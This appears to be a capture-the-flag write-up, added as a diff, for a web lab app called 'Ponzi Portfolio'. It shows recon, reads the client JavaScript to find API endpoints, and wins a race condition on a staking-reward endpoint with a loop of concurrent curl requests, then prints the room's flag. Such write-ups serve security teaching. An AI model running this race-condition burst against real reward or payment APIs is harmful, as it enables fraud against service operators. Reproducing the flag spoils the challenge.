@@ -1,0 +1,101 @@
+ Web Exploitation → Business Logic → Race Condition → API Abuse
+------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+##  Recon
+
+22/tcp   open  ssh     OpenSSH 9.6p1 Ubuntu
+3000/tcp open  http    Node.js Express framework
+| http-title: Ponzi Portfolio — Login
+|_Requested resource was /auth/login
+
+
+Express/Node on port 3000, redirecting unauthenticated requests to
+`/auth/login`.
+
+gobuster dir -u http://<target>:3000 -w /usr/share/wordlists/dirb/common.txt
+css         (Status: 301)
+dashboard   (Status: 401)
+js          (Status: 301)
+vault       (Status: 401)
+
+
+`/vault` returning `401` (rather than `404`) confirms it exists and is
+auth-gated — almost certainly the flag location referenced in the room
+briefing's "Whale Vault."
+
+------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+##  Mapping the App Logic
+
+The dashboard HTML revealed the reward mechanics directly:
+
+<p class="staking-desc">Earn <strong>50 PONZI</strong> every 24 hours by claiming your staking reward.</p>
+...
+<p class="vault-desc">Reach <strong>150 PONZI</strong> to unlock the Whale Vault and claim your exclusive reward.</p>
+
+
+50 PONZI per claim, 150 needed to unlock the vault — exactly **3 claims**,
+each gated by a 24-hour cooldown under normal use.
+
+The client-side JS (`/js/dashboard.js`) exposed the actual API surface:
+
+const resp = await fetch('/dashboard/api/me');   // balance, canClaim, secondsUntilClaim
+const resp = await fetch('/claim', { method: 'POST' });   // claim reward
+const resp = await fetch('/vault');   // returns { flag } if eligible
+
+-----------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+
+##  Confirming Normal (Locked) Behavior
+
+Registering an account and claiming once confirmed the expected 24-hour
+lock:
+
+curl -s -b cookies.txt http://<target>:3000/dashboard/api/me
+{"balance":50,"canClaim":false,"secondsUntilClaim":86242,...}
+
+-----------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+
+## Exploiting the Race Condition
+
+The plan: register a **fresh** account (guaranteed `canClaim: true`,
+`balance: 0`) and fire many concurrent `POST /claim` requests at the exact
+moment of first eligibility — the one window we fully control.
+
+curl -s -c cookies3.txt -X POST http://<target>:3000/auth/register \
+  -H "Content-Type: application/json" \
+  -d '{"username":"donkey3","password":"donkey3"}'
+
+curl -s -b cookies3.txt http://<target>:3000/dashboard/api/me
+
+{"balance":0,"canClaim":true,"secondsUntilClaim":0,...}
+
+
+Clean, claimable state confirmed. Fired 20 concurrent `POST /claim`
+requests using shell backgrounding:
+
+for i in $(seq 1 20); do
+  curl -s -b cookies3.txt -X POST http://<target>:3000/claim &
+done
+wait
+
+**Result — 3 requests succeeded before the lock took effect:**
+
+{"message":"Staking reward claimed successfully.","reward":50,"newBalance":150,"tier":"Whale","priceSnapshot":4.2}
+{"message":"Staking reward claimed successfully.","reward":50,"newBalance":150,"tier":"Whale","priceSnapshot":4.2}
+{"message":"Staking reward claimed successfully.","reward":50,"newBalance":150,"tier":"Whale","priceSnapshot":4.2}
+
+
+(The remaining ~17 requests correctly returned `"Reward already claimed."`,
+confirming the lock does eventually get applied — it just isn't atomic
+against a burst of near-simultaneous requests.)
+
+Balance jumped straight from `0` to `150` in a single burst — enough to
+cross the Whale threshold in seconds instead of three real days.
+
+-----------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+##  Opening the Vault
+
+curl -s -b cookies3.txt http://<target>:3000/vault
+
+THM{t0w3l_0n_th3_sunb3d_d0ubl3_sp3nt}
+
+-----------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+THM{t0w3l_0n_th3_sunb3d_d0ubl3_sp3nt}
